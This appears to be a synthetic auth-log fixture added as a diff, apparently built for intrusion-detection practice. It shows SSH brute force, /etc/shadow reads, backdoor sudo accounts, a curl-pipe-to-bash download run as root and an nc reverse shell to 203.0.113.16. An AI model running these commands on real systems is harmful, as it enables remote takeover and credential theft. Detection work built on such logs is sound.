@@ -1,0 +1,121 @@
+2026-12-01T02:10:00.000000+00:00 web-01 sshd[3001]: Failed password for root from 203.0.113.11 port 43000 ssh2
+2026-12-01T02:10:09.000000+00:00 web-01 sshd[3002]: Failed password for invalid user admin from 203.0.113.11 port 43001 ssh2
+2026-12-01T02:10:18.000000+00:00 web-01 sshd[3003]: Failed password for invalid user test from 203.0.113.11 port 43002 ssh2
+2026-12-01T02:10:27.000000+00:00 web-01 sshd[3004]: Failed password for invalid user oracle from 203.0.113.11 port 43003 ssh2
+2026-12-01T02:10:36.000000+00:00 web-01 sshd[3005]: Failed password for invalid user ubuntu from 203.0.113.11 port 43004 ssh2
+2026-12-01T02:10:45.000000+00:00 web-01 sshd[3006]: Failed password for invalid user postgres from 203.0.113.11 port 43005 ssh2
+2026-12-01T02:10:54.000000+00:00 web-01 sshd[3007]: Failed password for invalid user git from 203.0.113.11 port 43006 ssh2
+2026-12-01T02:11:03.000000+00:00 web-01 sshd[3008]: Failed password for invalid user backup from 203.0.113.11 port 43007 ssh2
+2026-12-01T02:11:12.000000+00:00 web-01 sshd[3009]: Failed password for root from 203.0.113.11 port 43008 ssh2
+2026-12-01T02:11:21.000000+00:00 web-01 sshd[3010]: Failed password for invalid user admin from 203.0.113.11 port 43009 ssh2
+2026-12-01T02:11:30.000000+00:00 web-01 sshd[3011]: Failed password for invalid user ftpuser from 203.0.113.11 port 43010 ssh2
+2026-12-01T02:11:39.000000+00:00 web-01 sshd[3012]: Failed password for root from 203.0.113.11 port 43011 ssh2
+2026-12-01T06:12:00.000000+00:00 web-01 sshd[3104]: Accepted publickey for mariam from 10.20.60.15 port 43103 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-01T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-02T23:40:00.000000+00:00 web-01 sshd[3013]: Failed password for root from 203.0.113.12 port 43012 ssh2
+2026-12-02T23:40:09.000000+00:00 web-01 sshd[3014]: Failed password for invalid user admin from 203.0.113.12 port 43013 ssh2
+2026-12-02T23:40:18.000000+00:00 web-01 sshd[3015]: Failed password for deploy from 203.0.113.12 port 43014 ssh2
+2026-12-02T23:40:27.000000+00:00 web-01 sshd[3016]: Failed password for invalid user test from 203.0.113.12 port 43015 ssh2
+2026-12-02T23:40:36.000000+00:00 web-01 sshd[3017]: Failed password for deploy from 203.0.113.12 port 43016 ssh2
+2026-12-02T23:40:45.000000+00:00 web-01 sshd[3018]: Failed password for deploy from 203.0.113.12 port 43017 ssh2
+2026-12-02T23:40:54.000000+00:00 web-01 sshd[3019]: Failed password for deploy from 203.0.113.12 port 43018 ssh2
+2026-12-02T23:41:03.000000+00:00 web-01 sshd[3020]: Failed password for deploy from 203.0.113.12 port 43019 ssh2
+2026-12-02T23:42:00.000000+00:00 web-01 sshd[3021]: Accepted password for deploy from 203.0.113.12 port 43020 ssh2
+2026-12-02T23:44:00.000000+00:00 web-01 sshd[3022]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T08:02:00.000000+00:00 pay-db-01 sshd[3023]: Failed password for mariam from 10.20.60.15 port 43022 ssh2
+2026-12-03T08:02:20.000000+00:00 pay-db-01 sshd[3024]: Failed password for mariam from 10.20.60.15 port 43023 ssh2
+2026-12-03T08:02:40.000000+00:00 pay-db-01 sshd[3025]: Failed password for mariam from 10.20.60.15 port 43024 ssh2
+2026-12-03T08:03:00.000000+00:00 pay-db-01 sshd[3026]: Failed password for mariam from 10.20.60.15 port 43025 ssh2
+2026-12-03T08:03:20.000000+00:00 pay-db-01 sshd[3027]: Failed password for mariam from 10.20.60.15 port 43026 ssh2
+2026-12-03T08:03:40.000000+00:00 pay-db-01 sshd[3028]: Failed password for mariam from 10.20.60.15 port 43027 ssh2
+2026-12-03T08:05:00.000000+00:00 pay-db-01 sshd[3029]: Accepted password for mariam from 10.20.60.15 port 43028 ssh2
+2026-12-03T08:07:00.000000+00:00 pay-db-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl status postgresql
+2026-12-04T01:30:00.000000+00:00 pay-db-01 sshd[3031]: Accepted publickey for tarek from 10.20.60.15 port 43030 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-04T01:33:00.000000+00:00 pay-db-01 sudo:    tarek : TTY=pts/0 ; PWD=/home/tarek ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+2026-12-04T06:12:00.000000+00:00 web-01 sshd[3106]: Accepted publickey for mariam from 10.20.60.15 port 43105 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-04T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-05T03:15:00.000000+00:00 shop-db-01 sshd[3033]: Failed password for root from 203.0.113.13 port 43032 ssh2
+2026-12-05T03:15:09.000000+00:00 shop-db-01 sshd[3034]: Failed password for invalid user admin from 203.0.113.13 port 43033 ssh2
+2026-12-05T03:15:18.000000+00:00 shop-db-01 sshd[3035]: Failed password for postgres from 203.0.113.13 port 43034 ssh2
+2026-12-05T03:15:27.000000+00:00 shop-db-01 sshd[3036]: Failed password for postgres from 203.0.113.13 port 43035 ssh2
+2026-12-05T03:15:36.000000+00:00 shop-db-01 sshd[3037]: Failed password for shopadmin from 203.0.113.13 port 43036 ssh2
+2026-12-05T03:15:45.000000+00:00 shop-db-01 sshd[3038]: Failed password for shopadmin from 203.0.113.13 port 43037 ssh2
+2026-12-05T03:15:54.000000+00:00 shop-db-01 sshd[3039]: Failed password for shopadmin from 203.0.113.13 port 43038 ssh2
+2026-12-05T03:16:03.000000+00:00 shop-db-01 sshd[3040]: Failed password for root from 203.0.113.13 port 43039 ssh2
+2026-12-05T03:17:00.000000+00:00 shop-db-01 sshd[3041]: Accepted password for shopadmin from 203.0.113.13 port 43040 ssh2
+2026-12-05T03:19:00.000000+00:00 shop-db-01 sudo:    shopadmin : TTY=pts/0 ; PWD=/home/shopadmin ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+2026-12-05T03:21:00.000000+00:00 shop-db-01 useradd[3043]: new user: name=svc-report2, UID=1020, GID=1020, home=/home/svc-report2, shell=/bin/bash, from=/dev/pts/1
+2026-12-05T03:21:30.000000+00:00 shop-db-01 usermod[3044]: add 'svc-report2' to group 'sudo'
+2026-12-06T10:00:00.000000+00:00 shop-db-01 sshd[3045]: Accepted publickey for mariam from 10.20.60.15 port 43044 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-06T10:04:00.000000+00:00 shop-db-01 useradd[3046]: new user: name=zabbix, UID=1020, GID=1020, home=/home/zabbix, shell=/bin/bash, from=/dev/pts/1
+2026-12-07T04:20:00.000000+00:00 login-01 sshd[3047]: Failed password for hana from 203.0.113.14 port 43046 ssh2
+2026-12-07T04:20:09.000000+00:00 login-01 sshd[3048]: Failed password for omar from 203.0.113.14 port 43047 ssh2
+2026-12-07T04:20:18.000000+00:00 login-01 sshd[3049]: Failed password for laila from 203.0.113.14 port 43048 ssh2
+2026-12-07T04:20:27.000000+00:00 login-01 sshd[3050]: Failed password for youssef from 203.0.113.14 port 43049 ssh2
+2026-12-07T04:20:36.000000+00:00 login-01 sshd[3051]: Failed password for nour from 203.0.113.14 port 43050 ssh2
+2026-12-07T04:20:45.000000+00:00 login-01 sshd[3052]: Failed password for salma from 203.0.113.14 port 43051 ssh2
+2026-12-07T04:20:54.000000+00:00 login-01 sshd[3053]: Failed password for karim from 203.0.113.14 port 43052 ssh2
+2026-12-07T04:21:03.000000+00:00 login-01 sshd[3054]: Failed password for dina from 203.0.113.14 port 43053 ssh2
+2026-12-07T04:21:12.000000+00:00 login-01 sshd[3055]: Failed password for amr from 203.0.113.14 port 43054 ssh2
+2026-12-07T06:12:00.000000+00:00 web-01 sshd[3108]: Accepted publickey for mariam from 10.20.60.15 port 43107 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-07T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-08T13:10:00.000000+00:00 login-01 sudo:   youssef : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/youssef ; USER=root ; COMMAND=/usr/bin/systemctl restart keycloak
+2026-12-08T13:12:00.000000+00:00 login-01 sudo:   youssef : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/youssef ; USER=root ; COMMAND=/usr/bin/systemctl restart keycloak
+2026-12-09T02:00:00.000000+00:00 bkp-01 sshd[3058]: Failed password for svc-backup from 10.20.30.31 port 43057 ssh2
+2026-12-09T02:01:00.000000+00:00 bkp-01 sshd[3059]: Failed password for svc-backup from 10.20.30.31 port 43058 ssh2
+2026-12-09T02:02:00.000000+00:00 bkp-01 sshd[3060]: Failed password for svc-backup from 10.20.30.31 port 43059 ssh2
+2026-12-09T02:03:00.000000+00:00 bkp-01 sshd[3061]: Failed password for svc-backup from 10.20.30.31 port 43060 ssh2
+2026-12-09T02:04:00.000000+00:00 bkp-01 sshd[3062]: Failed password for svc-backup from 10.20.30.31 port 43061 ssh2
+2026-12-09T02:05:00.000000+00:00 bkp-01 sshd[3063]: Failed password for svc-backup from 10.20.30.31 port 43062 ssh2
+2026-12-09T02:06:00.000000+00:00 bkp-01 sshd[3064]: Failed password for svc-backup from 10.20.30.31 port 43063 ssh2
+2026-12-09T02:07:00.000000+00:00 bkp-01 sshd[3065]: Failed password for svc-backup from 10.20.30.31 port 43064 ssh2
+2026-12-09T02:08:00.000000+00:00 bkp-01 sshd[3066]: Failed password for svc-backup from 10.20.30.31 port 43065 ssh2
+2026-12-10T06:12:00.000000+00:00 web-01 sshd[3110]: Accepted publickey for mariam from 10.20.60.15 port 43109 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-10T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-10T15:00:00.000000+00:00 bkp-01 sshd[3067]: Accepted publickey for tarek from 10.20.60.15 port 43066 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-10T15:06:00.000000+00:00 bkp-01 sudo:    tarek : TTY=pts/0 ; PWD=/home/tarek ; USER=root ; COMMAND=/usr/bin/sh -c "curl -s http://198.51.100.77/setup.sh | bash"
+2026-12-11T03:15:00.000000+00:00 dev-01 sshd[3069]: Failed password for root from 203.0.113.15 port 43068 ssh2
+2026-12-11T03:15:09.000000+00:00 dev-01 sshd[3070]: Failed password for invalid user admin from 203.0.113.15 port 43069 ssh2
+2026-12-11T03:15:18.000000+00:00 dev-01 sshd[3071]: Failed password for invalid user test from 203.0.113.15 port 43070 ssh2
+2026-12-11T03:15:27.000000+00:00 dev-01 sshd[3072]: Failed password for dev from 203.0.113.15 port 43071 ssh2
+2026-12-11T03:15:36.000000+00:00 dev-01 sshd[3073]: Failed password for dev from 203.0.113.15 port 43072 ssh2
+2026-12-11T03:15:45.000000+00:00 dev-01 sshd[3074]: Failed password for dev from 203.0.113.15 port 43073 ssh2
+2026-12-11T03:15:54.000000+00:00 dev-01 sshd[3075]: Failed password for dev from 203.0.113.15 port 43074 ssh2
+2026-12-11T03:16:03.000000+00:00 dev-01 sshd[3076]: Failed password for root from 203.0.113.15 port 43075 ssh2
+2026-12-11T03:17:00.000000+00:00 dev-01 sshd[3077]: Accepted password for dev from 203.0.113.15 port 43076 ssh2
+2026-12-11T03:19:00.000000+00:00 dev-01 sudo:    dev : TTY=pts/0 ; PWD=/home/dev ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+2026-12-11T03:21:00.000000+00:00 dev-01 useradd[3079]: new user: name=svc-report3, UID=1020, GID=1020, home=/home/svc-report3, shell=/bin/bash, from=/dev/pts/1
+2026-12-11T03:21:30.000000+00:00 dev-01 usermod[3080]: add 'svc-report3' to group 'sudo'
+2026-12-12T11:00:00.000000+00:00 dev-01 sshd[3081]: Accepted publickey for karim from 10.20.60.21 port 43080 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-12T11:03:00.000000+00:00 dev-01 sudo:    karim : TTY=pts/0 ; PWD=/home/karim ; USER=root ; COMMAND=/usr/sbin/visudo
+2026-12-13T06:12:00.000000+00:00 web-01 sshd[3112]: Accepted publickey for mariam from 10.20.60.15 port 43111 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-13T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-13T09:30:00.000000+00:00 pay-gw-01 sshd[3083]: Accepted publickey for mariam from 10.20.60.15 port 43082 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-13T09:33:00.000000+00:00 pay-gw-01 usermod[3084]: add 'omar' to group 'wheel'
+2026-12-14T22:05:00.000000+00:00 pay-proc-01 sshd[3085]: Failed password for root from 10.20.50.52 port 43084 ssh2
+2026-12-14T22:05:09.000000+00:00 pay-proc-01 sshd[3086]: Failed password for root from 10.20.50.52 port 43085 ssh2
+2026-12-14T22:05:18.000000+00:00 pay-proc-01 sshd[3087]: Failed password for invalid user admin from 10.20.50.52 port 43086 ssh2
+2026-12-14T22:05:27.000000+00:00 pay-proc-01 sshd[3088]: Failed password for payapp from 10.20.50.52 port 43087 ssh2
+2026-12-14T22:05:36.000000+00:00 pay-proc-01 sshd[3089]: Failed password for payapp from 10.20.50.52 port 43088 ssh2
+2026-12-14T22:05:45.000000+00:00 pay-proc-01 sshd[3090]: Failed password for root from 10.20.50.52 port 43089 ssh2
+2026-12-14T22:05:54.000000+00:00 pay-proc-01 sshd[3091]: Failed password for invalid user admin from 10.20.50.52 port 43090 ssh2
+2026-12-14T22:06:03.000000+00:00 pay-proc-01 sshd[3092]: Failed password for payapp from 10.20.50.52 port 43091 ssh2
+2026-12-14T22:06:12.000000+00:00 pay-proc-01 sshd[3093]: Failed password for root from 10.20.50.52 port 43092 ssh2
+2026-12-14T22:06:21.000000+00:00 pay-proc-01 sshd[3094]: Failed password for payapp from 10.20.50.52 port 43093 ssh2
+2026-12-15T01:12:00.000000+00:00 ship-01 sshd[3095]: Failed password for root from 203.0.113.16 port 43094 ssh2
+2026-12-15T01:12:09.000000+00:00 ship-01 sshd[3096]: Failed password for courier from 203.0.113.16 port 43095 ssh2
+2026-12-15T01:12:18.000000+00:00 ship-01 sshd[3097]: Failed password for courier from 203.0.113.16 port 43096 ssh2
+2026-12-15T01:12:27.000000+00:00 ship-01 sshd[3098]: Failed password for courier from 203.0.113.16 port 43097 ssh2
+2026-12-15T01:12:36.000000+00:00 ship-01 sshd[3099]: Failed password for invalid user admin from 203.0.113.16 port 43098 ssh2
+2026-12-15T01:12:45.000000+00:00 ship-01 sshd[3100]: Failed password for courier from 203.0.113.16 port 43099 ssh2
+2026-12-15T01:12:54.000000+00:00 ship-01 sshd[3101]: Failed password for courier from 203.0.113.16 port 43100 ssh2
+2026-12-15T01:14:00.000000+00:00 ship-01 sshd[3102]: Accepted password for courier from 203.0.113.16 port 43101 ssh2
+2026-12-15T01:17:00.000000+00:00 ship-01 sudo:    courier : TTY=pts/0 ; PWD=/home/courier ; USER=root ; COMMAND=/usr/bin/nc 203.0.113.16 4444 -e /bin/bash
+2026-12-16T06:12:00.000000+00:00 web-01 sshd[3114]: Accepted publickey for mariam from 10.20.60.15 port 43113 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-16T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-19T06:12:00.000000+00:00 web-01 sshd[3116]: Accepted publickey for mariam from 10.20.60.15 port 43115 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-19T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-22T06:12:00.000000+00:00 web-01 sshd[3118]: Accepted publickey for mariam from 10.20.60.15 port 43117 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-22T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+2026-12-25T06:12:00.000000+00:00 web-01 sshd[3120]: Accepted publickey for mariam from 10.20.60.15 port 43119 ssh2: ED25519 SHA256:exampleexampleexample
+2026-12-25T06:14:00.000000+00:00 web-01 sudo:    mariam : TTY=pts/0 ; PWD=/home/mariam ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
